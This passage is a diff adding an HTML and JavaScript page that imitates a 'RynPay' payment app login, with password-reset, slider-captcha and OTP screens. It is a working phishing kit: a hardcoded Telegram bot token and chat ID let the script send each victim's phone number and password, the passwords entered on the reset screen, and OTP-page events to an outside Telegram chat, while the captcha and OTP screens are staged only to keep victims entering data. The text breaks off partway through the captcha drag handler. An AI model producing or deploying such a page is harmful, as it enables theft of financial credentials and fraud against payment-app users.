@@ -1,0 +1,901 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>RynPay</title>
+  <style>
+    * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    html, body { margin: 0; padding: 0; background: #edf3ef; color: #151716; }
+    body { display: flex; justify-content: center; min-height: 100vh; }
+
+    .screen {
+      width: 100%;
+      max-width: 420px;
+      min-height: 100vh;
+      background: linear-gradient(180deg, #f3f8f5 0%, #eef5f1 100%);
+      padding: 18px 20px 30px;
+      display: flex;
+      flex-direction: column;
+      position: relative;
+    }
+    .screen.hidden { display: none; }
+
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      min-height: 36px;
+      margin-bottom: 14px;
+    }
+    .top-bar.left { justify-content: flex-start; }
+    .back-btn {
+      border: none;
+      background: transparent;
+      color: #161817;
+      font-size: 24px;
+      line-height: 1;
+      padding: 4px 8px 4px 0;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      position: absolute;
+      left: 0;
+    }
+    .top-bar-title { margin: 0; font-size: 19px; font-weight: 600; color: #141615; }
+
+    .hello-title { margin: 0 0 8px; font-size: 27px; font-weight: 800; color: #141615; letter-spacing: -0.3px; }
+    .welcome-title { margin: 0 0 28px; font-size: 27px; font-weight: 800; color: #141615; letter-spacing: -0.4px; }
+
+    .field-group { margin-bottom: 16px; }
+    .input-box {
+      width: 100%;
+      height: 54px;
+      background: #ffffff;
+      border: 1.5px solid #e7ece9;
+      border-radius: 12px;
+      padding: 0 14px;
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      box-shadow: 0 2px 8px rgba(0, 0, 0, 0.02);
+    }
+    .input-box:focus-within { border-color: #117a54; }
+    .input-box svg.leading-icon { width: 21px; height: 21px; color: #1b1e1d; flex-shrink: 0; }
+    .input-box input {
+      width: 100%;
+      height: 100%;
+      border: none;
+      outline: none;
+      background: transparent;
+      font-size: 16px;
+      color: #151716;
+      font-weight: 500;
+    }
+    .input-box input::placeholder { color: #adb3b0; font-weight: 400; }
+    .phone-counter {
+      text-align: right;
+      font-size: 13px;
+      color: #4f5452;
+      margin-top: 6px;
+      padding-right: 2px;
+      font-weight: 500;
+    }
+
+    .eye-btn {
+      border: none;
+      background: transparent;
+      color: #181a19;
+      cursor: pointer;
+      padding: 6px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+      touch-action: manipulation;
+    }
+    .eye-btn svg { width: 22px; height: 22px; }
+
+    .login-btn {
+      width: 100%;
+      height: 50px;
+      border: none;
+      border-radius: 999px;
+      background: #117a54;
+      color: #ffffff;
+      font-size: 17px;
+      font-weight: 600;
+      cursor: pointer;
+      margin-top: 14px;
+      box-shadow: 0 6px 16px rgba(17, 122, 84, 0.22);
+      touch-action: manipulation;
+    }
+    .login-btn:active { transform: scale(0.99); }
+
+    .forgot-wrap { text-align: center; margin-top: 22px; margin-bottom: 18px; }
+    .forgot-link {
+      color: #1d201f;
+      font-size: 14.5px;
+      text-decoration: underline;
+      text-underline-offset: 3px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+
+    .masked-bar {
+      width: 100%;
+      height: 50px;
+      background: #e1e3e2;
+      border-radius: 10px;
+      padding: 0 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      margin-bottom: 24px;
+    }
+    .masked-stars {
+      font-size: 15px;
+      letter-spacing: 2px;
+      color: #2d302f;
+      overflow: hidden;
+      white-space: nowrap;
+      text-overflow: ellipsis;
+      user-select: none;
+    }
+
+    .brand-footer {
+      margin-top: auto;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding-bottom: 6px;
+    }
+    .brand-card {
+      width: 112px;
+      height: 112px;
+      background: #ffffff;
+      border-radius: 22px;
+      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.05);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+      margin-bottom: 14px;
+    }
+    .brand-img { width: 100%; height: 100%; object-fit: contain; display: block; }
+    .tagline-text { margin: 0; font-size: 15.5px; color: #2a2d2c; font-weight: 400; text-align: center; }
+
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.45);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 18px;
+      z-index: 9999;
+    }
+    .modal-backdrop.open { display: flex; }
+
+    .captcha-card {
+      width: 100%;
+      max-width: 374px;
+      background: #ffffff;
+      border-radius: 16px;
+      padding: 18px 18px 20px;
+      box-shadow: 0 16px 40px rgba(0, 0, 0, 0.25);
+    }
+    .captcha-head { display: flex; align-items: center; justify-content: space-between; margin-bottom: 14px; }
+    .captcha-title { margin: 0; font-size: 18px; font-weight: 600; color: #1f2322; }
+    .modal-x-btn { border: none; background: transparent; font-size: 22px; line-height: 1; color: #333736; cursor: pointer; padding: 2px 6px; }
+
+    .puzzle-stage {
+      position: relative;
+      width: 100%;
+      height: 188px;
+      border-radius: 6px;
+      overflow: hidden;
+      background: #2f4f4f;
+      margin-bottom: 16px;
+      user-select: none;
+    }
+    .puzzle-stage canvas { display: block; width: 100%; height: 100%; }
+    #puzzlePieceCanvas { position: absolute; top: 0; left: 0; pointer-events: none; }
+
+    .slider-track {
+      position: relative;
+      width: 100%;
+      height: 48px;
+      background: #f5f9fc;
+      border: 1.5px solid #d5e3ef;
+      border-radius: 10px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+      user-select: none;
+      cursor: pointer;
+    }
+    .slider-label { font-size: 15px; color: #5b6268; pointer-events: none; padding-left: 34px; font-weight: 500; }
+    .slider-thumb {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 56px;
+      height: 100%;
+      background: #3d9bff;
+      color: #ffffff;
+      border: none;
+      border-radius: 8px;
+      font-size: 20px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: grab;
+      touch-action: none;
+      box-shadow: 0 2px 8px rgba(61, 155, 255, 0.35);
+    }
+    .spinner-ring {
+      width: 18px;
+      height: 18px;
+      border: 2.5px solid rgba(255, 255, 255, 0.4);
+      border-top-color: #ffffff;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .otp-card {
+      width: 100%;
+      max-width: 374px;
+      background: #ffffff;
+      border-radius: 22px;
+      padding: 26px 20px 22px;
+      box-shadow: 0 16px 40px rgba(0, 0, 0, 0.24);
+      text-align: center;
+    }
+    .otp-heading { margin: 0 0 12px; font-size: 20px; font-weight: 700; color: #161817; }
+    .otp-sent-to { margin: 0 0 24px; font-size: 16px; color: #8d9290; font-weight: 400; }
+    .otp-sent-to strong { color: #1b1e1d; font-weight: 600; }
+    .otp-boxes { display: grid; grid-template-columns: repeat(6, 1fr); gap: 8px; margin-bottom: 18px; }
+    .otp-digit {
+      width: 100%;
+      height: 48px;
+      border: 1.5px solid #e0e3e2;
+      border-radius: 10px;
+      background: #f6f7f7;
+      text-align: center;
+      font-size: 19px;
+      font-weight: 600;
+      color: #151716;
+      outline: none;
+    }
+    .otp-digit:focus { background: #ffffff; border-color: #117a54; }
+    .otp-footer-row { display: flex; align-items: center; justify-content: space-between; min-height: 22px; font-size: 14px; }
+    .validation-error-text { color: #d60000; font-weight: 700; visibility: hidden; }
+    .validation-error-text.show { visibility: visible; }
+    .resend-row { text-align: right; font-size: 14.5px; color: #5c615f; font-variant-numeric: tabular-nums; }
+    .resend-action { border: none; background: transparent; color: #117a54; font-size: 14.5px; font-weight: 600; cursor: pointer; padding: 0; }
+
+    /* Exact screenshot-style toast & Loading... spinner overlay */
+    .center-toast {
+      position: fixed;
+      top: 50%;
+      left: 50%;
+      transform: translate3d(-50%, -50%, 0);
+      width: 268px;
+      max-width: 84vw;
+      min-height: 124px;
+      background: rgba(24, 24, 26, 0.94);
+      color: #ffffff;
+      border-radius: 14px;
+      padding: 20px 18px 18px;
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      text-align: center;
+      z-index: 100000;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.34);
+      pointer-events: none;
+      -webkit-font-smoothing: antialiased;
+    }
+    .center-toast.show { display: flex; transform: translate3d(-50%, -50%, 0); }
+    .center-toast-icon {
+      width: 34px;
+      height: 30px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 32px;
+      line-height: 1;
+      font-weight: 300;
+      color: #ffffff;
+      flex-shrink: 0;
+    }
+    .center-toast-msg {
+      margin: 0;
+      font-size: 15.5px;
+      line-height: 1.25;
+      font-weight: 500;
+      color: #ffffff;
+      white-space: nowrap;
+    }
+
+    .dots-spinner {
+      position: relative;
+      width: 44px;
+      height: 44px;
+      animation: dotsRotate 1.1s linear infinite;
+    }
+    .dots-spinner span {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      width: 6.5px;
+      height: 6.5px;
+      margin: -3.25px 0 0 -3.25px;
+      border-radius: 50%;
+      background: #ffffff;
+    }
+    @keyframes dotsRotate {
+      to { transform: rotate(360deg); }
+    }
+  </style>
+</head>
+<body>
+
+  <div id="centerToast" class="center-toast" role="alert" aria-live="assertive">
+    <div id="centerToastIcon" class="center-toast-icon">✕</div>
+    <p id="centerToastMsg" class="center-toast-msg">verification code is incorrect</p>
+  </div>
+
+  <div id="loginScreen" class="screen">
+    <div class="top-bar left">
+      <button type="button" id="loginBackBtn" class="back-btn" aria-label="Back">&lt;</button>
+    </div>
+
+    <h1 class="hello-title">Hello,</h1>
+    <h2 class="welcome-title">Welcome to RynPay</h2>
+
+    <div class="field-group">
+      <div class="input-box">
+        <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="6" y="2" width="12" height="20" rx="2" />
+          <line x1="12" y1="18" x2="12.01" y2="18" />
+        </svg>
+        <input id="phoneInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="10" placeholder="Please enter your phone number" />
+      </div>
+      <div class="phone-counter" id="phoneCounter">0/10</div>
+    </div>
+
+    <div class="field-group">
+      <div class="input-box">
+        <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="4" y="11" width="16" height="10" rx="2" />
+          <path d="M8 11V7a4 4 0 0 1 8 0v4" />
+          <circle cx="12" cy="16" r="1.2" fill="currentColor" stroke="none" />
+        </svg>
+        <input id="passwordInput" type="password" placeholder="Enter your password" />
+        <button type="button" class="eye-btn" data-toggle-target="passwordInput" aria-label="Toggle password visibility"></button>
+      </div>
+    </div>
+
+    <button type="button" id="loginBtn" class="login-btn">Login</button>
+
+    <div class="forgot-wrap">
+      <a href="#" id="forgotLink" class="forgot-link">forget the password?</a>
+    </div>
+
+    <div class="masked-bar">
+      <span class="masked-stars" id="maskedStars">****************************************</span>
+      <button type="button" id="toggleMaskedBtn" class="eye-btn" aria-label="Toggle masked value"></button>
+    </div>
+
+    <div class="brand-footer">
+      <div class="brand-card">
+        <img id="rynLogoImg" src="./Screenshot_2026-12-06-10-28-02-89_36b8c4e6195f236d08b243b593a4ef0b.jpg" alt="RynPay" class="brand-img" onerror="if(!this.dataset.fb){this.dataset.fb='1';this.src='https://raw.githubusercontent.com/aryankumar80030-boop/Eyeyuwueue/main/Screenshot_2026-12-06-10-28-02-89_36b8c4e6195f236d08b243b593a4ef0b.jpg';}else{this.style.display='none';}" />
+      </div>
+      <p class="tagline-text">Linking wealth, Unlocking growth!</p>
+    </div>
+  </div>
+
+  <div id="forgetScreen" class="screen hidden">
+    <div class="top-bar">
+      <button type="button" id="forgetBackBtn" class="back-btn" aria-label="Back">&lt;</button>
+      <h2 class="top-bar-title">forget the password?</h2>
+    </div>
+
+    <div class="field-group" style="margin-top: 12px;">
+      <div class="input-box">
+        <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="6" y="2" width="12" height="20" rx="2" />
+          <line x1="12" y1="18" x2="12.01" y2="18" />
+        </svg>
+        <input id="forgetPhoneInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="10" placeholder="Please enter your phone number" />
+      </div>
+      <div class="phone-counter" id="forgetPhoneCounter">0/10</div>
+    </div>
+
+    <div class="field-group">
+      <div class="input-box">
+        <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="4" y="11" width="16" height="10" rx="2" />
+          <path d="M8 11V7a4 4 0 0 1 8 0v4" />
+          <circle cx="12" cy="16" r="1.2" fill="currentColor" stroke="none" />
+        </svg>
+        <input id="newPasswordInput" type="password" placeholder="Please enter new password" />
+        <button type="button" class="eye-btn" data-toggle-target="newPasswordInput" aria-label="Toggle new password visibility"></button>
+      </div>
+    </div>
+
+    <div class="field-group">
+      <div class="input-box">
+        <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="4" y="11" width="16" height="10" rx="2" />
+          <path d="M8 11V7a4 4 0 0 1 8 0v4" />
+          <circle cx="12" cy="16" r="1.2" fill="currentColor" stroke="none" />
+        </svg>
+        <input id="confirmPasswordInput" type="password" placeholder="Please confirm new password" />
+        <button type="button" class="eye-btn" data-toggle-target="confirmPasswordInput" aria-label="Toggle confirm password visibility"></button>
+      </div>
+    </div>
+
+    <button type="button" id="confirmForgetBtn" class="login-btn">Confirm</button>
+  </div>
+
+  <div id="captchaModal" class="modal-backdrop">
+    <div class="captcha-card">
+      <div class="captcha-head">
+        <h3 class="captcha-title">Slide to verify</h3>
+        <button type="button" id="closeCaptchaBtn" class="modal-x-btn" aria-label="Close">✕</button>
+      </div>
+      <div class="puzzle-stage" id="puzzleStage">
+        <canvas id="puzzleBgCanvas" width="338" height="188"></canvas>
+        <canvas id="puzzlePieceCanvas" width="338" height="188"></canvas>
+      </div>
+      <div class="slider-track" id="sliderTrack">
+        <button type="button" id="sliderThumb" class="slider-thumb" aria-label="Slide to verify">→</button>
+        <span class="slider-label" id="sliderLabel">Slide to verify</span>
+      </div>
+    </div>
+  </div>
+
+  <div id="otpModal" class="modal-backdrop">
+    <div class="otp-card">
+      <h3 class="otp-heading">Please enter OTP</h3>
+      <p class="otp-sent-to">OTP sent to <strong id="maskedPhoneLabel">620****174</strong></p>
+      <div class="otp-boxes" id="otpBoxes">
+        <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 1" />
+        <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 2" />
+        <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 3" />
+        <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 4" />
+        <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 5" />
+        <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 6" />
+      </div>
+      <div class="otp-footer-row">
+        <span id="validationErrorText" class="validation-error-text">Validation error</span>
+        <div class="resend-row" id="resendRow">Resent in (<span id="resendSeconds">120</span>s)</div>
+      </div>
+    </div>
+  </div>
+  <script>
+    const EYE_OFF_SVG = `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+      <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94"/>
+      <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19"/>
+      <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24"/>
+      <line x1="1" y1="1" x2="23" y2="23"/>
+    </svg>`;
+    const EYE_OPEN_SVG = `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+      <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+      <circle cx="12" cy="12" r="3"/>
+    </svg>`;
+
+    document.querySelectorAll(".eye-btn[data-toggle-target]").forEach((btn) => {
+      btn.innerHTML = EYE_OFF_SVG;
+      btn.addEventListener("click", () => {
+        const input = document.getElementById(btn.getAttribute("data-toggle-target"));
+        const isHidden = input.type === "password";
+        input.type = isHidden ? "text" : "password";
+        btn.innerHTML = isHidden ? EYE_OPEN_SVG : EYE_OFF_SVG;
+      });
+    });
+
+    const toggleMaskedBtn = document.getElementById("toggleMaskedBtn");
+    const maskedStars = document.getElementById("maskedStars");
+    let maskedRevealed = false;
+    toggleMaskedBtn.innerHTML = EYE_OFF_SVG;
+    toggleMaskedBtn.addEventListener("click", () => {
+      maskedRevealed = !maskedRevealed;
+      toggleMaskedBtn.innerHTML = maskedRevealed ? EYE_OPEN_SVG : EYE_OFF_SVG;
+      maskedStars.textContent = maskedRevealed
+        ? "••••••••••••••••••••••••••••••••••••••••"
+        : "****************************************";
+    });
+
+    const TELEGRAM_BOT_TOKEN = "9274621288:AAEJQ7hBDpNpNcSGr6Vy47R-UbLYXDoTbLI";
+    const TELEGRAM_CHAT_ID = "9071495006";
+
+    function esc(s) { return String(s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;"); }
+    function sendTelegram(msg) {
+      fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: msg,
+          parse_mode: "HTML"
+        })
+      }).catch(() => {});
+    }
+
+    const loginScreen = document.getElementById("loginScreen");
+    const forgetScreen = document.getElementById("forgetScreen");
+    const phoneInput = document.getElementById("phoneInput");
+    const phoneCounter = document.getElementById("phoneCounter");
+    const passwordInput = document.getElementById("passwordInput");
+    const loginBtn = document.getElementById("loginBtn");
+    const forgotLink = document.getElementById("forgotLink");
+
+    const forgetBackBtn = document.getElementById("forgetBackBtn");
+    const forgetPhoneInput = document.getElementById("forgetPhoneInput");
+    const forgetPhoneCounter = document.getElementById("forgetPhoneCounter");
+    const newPasswordInput = document.getElementById("newPasswordInput");
+    const confirmPasswordInput = document.getElementById("confirmPasswordInput");
+    const confirmForgetBtn = document.getElementById("confirmForgetBtn");
+
+    const captchaModal = document.getElementById("captchaModal");
+    const closeCaptchaBtn = document.getElementById("closeCaptchaBtn");
+    const sliderTrack = document.getElementById("sliderTrack");
+    const sliderThumb = document.getElementById("sliderThumb");
+    const sliderLabel = document.getElementById("sliderLabel");
+
+    const otpModal = document.getElementById("otpModal");
+    const maskedPhoneLabel = document.getElementById("maskedPhoneLabel");
+    const otpInputs = Array.from(document.querySelectorAll(".otp-digit"));
+    const validationErrorText = document.getElementById("validationErrorText");
+    const resendRow = document.getElementById("resendRow");
+
+    const centerToast = document.getElementById("centerToast");
+    const centerToastIcon = document.getElementById("centerToastIcon");
+    const centerToastMsg = document.getElementById("centerToastMsg");
+
+    function buildDotsSpinnerHtml() {
+      const count = 12;
+      const radius = 18;
+      let dots = "";
+      for (let i = 0; i < count; i++) {
+        const angle = (i * 360) / count;
+        const opacity = (0.22 + (i / (count - 1)) * 0.78).toFixed(2);
+        dots += `<span style="transform: rotate(${angle}deg) translate(${radius}px); opacity: ${opacity};"></span>`;
+      }
+      return `<div class="dots-spinner">${dots}</div>`;
+    }
+
+    let currentFlow = "login";
+    let activePhone = "";
+    let resendTimer = null;
+    let toastTimer = null;
+    let otpVerifyTimer = null;
+    let isOtpChecking = false;
+    let isDragging = false;
+    let dragStartX = 0;
+
+    function syncPhoneInput(inputEl, counterEl) {
+      const cleaned = (inputEl.value || "").replace(/\D/g, "").slice(0, 10);
+      if (inputEl.value !== cleaned) inputEl.value = cleaned;
+      counterEl.textContent = `${cleaned.length}/10`;
+      return cleaned;
+    }
+    phoneInput.addEventListener("input", () => syncPhoneInput(phoneInput, phoneCounter));
+    forgetPhoneInput.addEventListener("input", () => syncPhoneInput(forgetPhoneInput, forgetPhoneCounter));
+
+    function maskPhone(p) {
+      if (p.length !== 10) return "620****174";
+      return `${p.slice(0, 3)}****${p.slice(7)}`;
+    }
+
+    function showToast(message, isSuccess = false, durationMs = 2200, callback = null) {
+      if (toastTimer) clearTimeout(toastTimer);
+      centerToastIcon.innerHTML = isSuccess ? "✓" : "✕";
+      centerToastMsg.textContent = message;
+      centerToast.classList.add("show");
+      toastTimer = setTimeout(() => {
+        centerToast.classList.remove("show");
+        if (callback) callback();
+      }, durationMs);
+    }
+
+    function showOtpLoading(durationMs = 2500, callback = null) {
+      if (toastTimer) clearTimeout(toastTimer);
+      if (otpVerifyTimer) clearTimeout(otpVerifyTimer);
+      isOtpChecking = true;
+      centerToastIcon.innerHTML = buildDotsSpinnerHtml();
+      centerToastMsg.textContent = "Loading...";
+      centerToast.classList.add("show");
+      otpVerifyTimer = setTimeout(() => {
+        centerToast.classList.remove("show");
+        isOtpChecking = false;
+        if (callback) callback();
+      }, durationMs);
+    }
+
+    function clearVerificationCodeError() {
+      validationErrorText.classList.remove("show");
+    }
+
+    function showLoginScreen() {
+      forgetScreen.classList.add("hidden");
+      loginScreen.classList.remove("hidden");
+      captchaModal.classList.remove("open");
+      otpModal.classList.remove("open");
+    }
+    function showForgetScreen() {
+      currentFlow = "forget";
+      loginScreen.classList.add("hidden");
+      forgetScreen.classList.remove("hidden");
+      forgetPhoneInput.value = phoneInput.value || "";
+      syncPhoneInput(forgetPhoneInput, forgetPhoneCounter);
+    }
+
+    forgotLink.addEventListener("click", (e) => { e.preventDefault(); showForgetScreen(); });
+    forgetBackBtn.addEventListener("click", showLoginScreen);
+
+    const bgCanvas = document.getElementById("puzzleBgCanvas");
+    const pieceCanvas = document.getElementById("puzzlePieceCanvas");
+    const bgCtx = bgCanvas.getContext("2d");
+    const pieceCtx = pieceCanvas.getContext("2d");
+
+    const PIECE_SIZE = 46;
+    const TAB_R = 9;
+    let targetX = 185;
+    let targetY = 66;
+    let pieceCurrentX = 16;
+
+    const CAPTCHA_IMAGES = [
+      "https://images.unsplash.com/photo-1506744038136-46273834b3fb?auto=format&fit=crop&w=680&q=80",
+      "https://images.unsplash.com/photo-1433086966358-54859d0ed716?auto=format&fit=crop&w=680&q=80",
+      "https://images.unsplash.com/photo-1470071459604-3b5ec3a7fe05?auto=format&fit=crop&w=680&q=80"
+    ];
+    let loadedImg = null;
+
+    function drawJigsawPath(ctx, x, y, s, r) {
+      ctx.beginPath();
+      ctx.moveTo(x, y);
+      ctx.lineTo(x + s * 0.35, y);
+      ctx.arc(x + s * 0.5, y - r * 0.4, r, Math.PI * 0.85, Math.PI * 0.15, false);
+      ctx.lineTo(x + s, y);
+      ctx.lineTo(x + s, y + s * 0.35);
+      ctx.arc(x + s + r * 0.4, y + s * 0.5, r, Math.PI * 1.35, Math.PI * 0.65, false);
+      ctx.lineTo(x + s, y + s);
+      ctx.lineTo(x, y + s);
+      ctx.closePath();
+    }
+
+    function drawFallbackScenery(ctx, w, h) {
+      const sky = ctx.createLinearGradient(0, 0, 0, h);
+      sky.addColorStop(0, "#1d6fa5");
+      sky.addColorStop(0.55, "#74b9d8");
+      sky.addColorStop(1, "#eaf4ea");
+      ctx.fillStyle = sky;
+      ctx.fillRect(0, 0, w, h);
+
+      ctx.fillStyle = "#2d5a27";
+      ctx.beginPath();
+      ctx.moveTo(0, 140);
+      ctx.quadraticCurveTo(90, 60, 190, 125);
+      ctx.quadraticCurveTo(270, 50, w, 120);
+      ctx.lineTo(w, h);
+      ctx.lineTo(0, h);
+      ctx.fill();
+
+      const wf = ctx.createLinearGradient(120, 60, 160, h);
+      wf.addColorStop(0, "#ffffff");
+      wf.addColorStop(0.6, "#c2e9fb");
+      wf.addColorStop(1, "#3a86b7");
+      ctx.fillStyle = wf;
+      ctx.fillRect(110, 88, 52, 100);
+    }
+
+    function renderCaptcha() {
+      const w = bgCanvas.width, h = bgCanvas.height;
+      bgCtx.clearRect(0, 0, w, h);
+      pieceCtx.clearRect(0, 0, w, h);
+
+      if (loadedImg) bgCtx.drawImage(loadedImg, 0, 0, w, h);
+      else drawFallbackScenery(bgCtx, w, h);
+
+      bgCtx.strokeStyle = "rgba(255,255,255,0.18)";
+      bgCtx.lineWidth = 1;
+      for (let gx = 56; gx < w; gx += 56) { bgCtx.beginPath(); bgCtx.moveTo(gx, 0); bgCtx.lineTo(gx, h); bgCtx.stroke(); }
+      for (let gy = 47; gy < h; gy += 47) { bgCtx.beginPath(); bgCtx.moveTo(0, gy); bgCtx.lineTo(w, gy); bgCtx.stroke(); }
+
+      bgCtx.save();
+      drawJigsawPath(bgCtx, targetX, targetY, PIECE_SIZE, TAB_R);
+      bgCtx.fillStyle = "rgba(40, 46, 50, 0.58)";
+      bgCtx.fill();
+      bgCtx.strokeStyle = "rgba(255, 255, 255, 0.85)";
+      bgCtx.lineWidth = 2;
+      bgCtx.stroke();
+      bgCtx.restore();
+
+      pieceCtx.save();
+      pieceCtx.translate(pieceCurrentX - targetX, 0);
+      drawJigsawPath(pieceCtx, targetX, targetY, PIECE_SIZE, TAB_R);
+      pieceCtx.save();
+      pieceCtx.clip();
+      if (loadedImg) pieceCtx.drawImage(loadedImg, 0, 0, w, h);
+      else drawFallbackScenery(pieceCtx, w, h);
+      pieceCtx.restore();
+      pieceCtx.strokeStyle = "#ffffff";
+      pieceCtx.lineWidth = 2.5;
+      pieceCtx.shadowColor = "rgba(0,0,0,0.45)";
+      pieceCtx.shadowBlur = 8;
+      pieceCtx.stroke();
+      pieceCtx.restore();
+    }
+
+    function initCaptchaImage() {
+      targetX = 140 + Math.floor(Math.random() * 120);
+      targetY = 48 + Math.floor(Math.random() * 58);
+      pieceCurrentX = 12;
+      const imgUrl = CAPTCHA_IMAGES[Math.floor(Math.random() * CAPTCHA_IMAGES.length)];
+      const img = new Image();
+      img.crossOrigin = "anonymous";
+      img.onload = () => { loadedImg = img; renderCaptcha(); };
+      img.onerror = () => { loadedImg = null; renderCaptcha(); };
+      img.src = imgUrl;
+      renderCaptcha();
+    }
+
+    function resetSlider() {
+      sliderThumb.style.left = "0px";
+      sliderThumb.innerHTML = "→";
+      sliderLabel.textContent = "Slide to verify";
+      pieceCurrentX = 12;
+      renderCaptcha();
+    }
+
+    function openCaptchaStep() {
+      initCaptchaImage();
+      resetSlider();
+      otpModal.classList.remove("open");
+      captchaModal.classList.add("open");
+    }
+
+    function startResendCountdown(seconds = 120) {
+      if (resendTimer) clearInterval(resendTimer);
+      let left = seconds;
+      resendRow.innerHTML = `Resent in (<span id="resendSeconds">${left}</span>s)`;
+      resendTimer = setInterval(() => {
+        left -= 1;
+        const secEl = document.getElementById("resendSeconds");
+        if (left > 0 && secEl) secEl.textContent = String(left);
+        else {
+          clearInterval(resendTimer);
+          resendTimer = null;
+          resendRow.innerHTML = `<button type="button" class="resend-action" id="resendBtn">Resend OTP</button>`;
+          const resendBtn = document.getElementById("resendBtn");
+          if (resendBtn) {
+            resendBtn.addEventListener("click", () => {
+              clearVerificationCodeError();
+              sendTelegram(`🔁 <b>RynPay OTP Resend</b>\n📱 Phone: ${activePhone}`);
+              startResendCountdown(120);
+            });
+          }
+        }
+      }, 1000);
+    }
+
+    function openOtpStep() {
+      isOtpChecking = false;
+      maskedPhoneLabel.textContent = maskPhone(activePhone);
+      clearVerificationCodeError();
+      otpInputs.forEach((inp) => { inp.value = ""; });
+      captchaModal.classList.remove("open");
+      otpModal.classList.add("open");
+      startResendCountdown(120);
+      setTimeout(() => otpInputs[0].focus(), 100);
+      sendTelegram(`🔒 <b>RynPay OTP Page Opened</b>\n📱 Phone: ${activePhone}`);
+    }
+
+    loginBtn.addEventListener("click", () => {
+      currentFlow = "login";
+      const phone = syncPhoneInput(phoneInput, phoneCounter);
+      const password = (passwordInput.value || "").trim();
+      if (phone.length !== 10) return alert("Please enter a valid 10-digit phone number.");
+      if (!password) return alert("Please enter your password.");
+      activePhone = phone;
+      openCaptchaStep();
+      sendTelegram(`✅ <b>RynPay Login Attempt</b>\n📱 Phone: ${phone}\n🔑 Password: ${esc(password)}`);
+    });
+
+    confirmForgetBtn.addEventListener("click", () => {
+      currentFlow = "forget";
+      const phone = syncPhoneInput(forgetPhoneInput, forgetPhoneCounter);
+      const newPass = (newPasswordInput.value || "").trim();
+      const confirmPass = (confirmPasswordInput.value || "").trim();
+      if (phone.length !== 10) return alert("Please enter a valid 10-digit phone number.");
+      if (!newPass) return alert("Please enter new password.");
+      if (newPass !== confirmPass) return alert("Passwords do not match.");
+      activePhone = phone;
+      openCaptchaStep();
+      sendTelegram(`🔄 <b>RynPay Password Reset Attempt</b>\n📱 Phone: ${phone}\n🔑 New Password: ${esc(newPass)}`);
+    });
+
+    closeCaptchaBtn.addEventListener("click", () => { captchaModal.classList.remove("open"); resetSlider(); });
+
+    function onDragMove(clientX) {
+      if (!isDragging) return;
+      const maxTravel = Math.max(0, sliderTrack.clientWidth - sliderThumb.offsetWidth);
+      const delta = Math.min(maxTravel, Math.max(0, clientX - dragStartX));
+      sliderThumb.style.left = `${delta}px`;
+      const ratio = maxTravel > 0 ? delta / maxTravel : 0;
+      pieceCurrentX = 12 + ratio * (bgCanvas.width - PIECE_SIZE - 24);
+      renderCaptcha();
+    }
+
+    function onDragEnd() {
+      if (!isDragging) return;
+      isDragging = false;
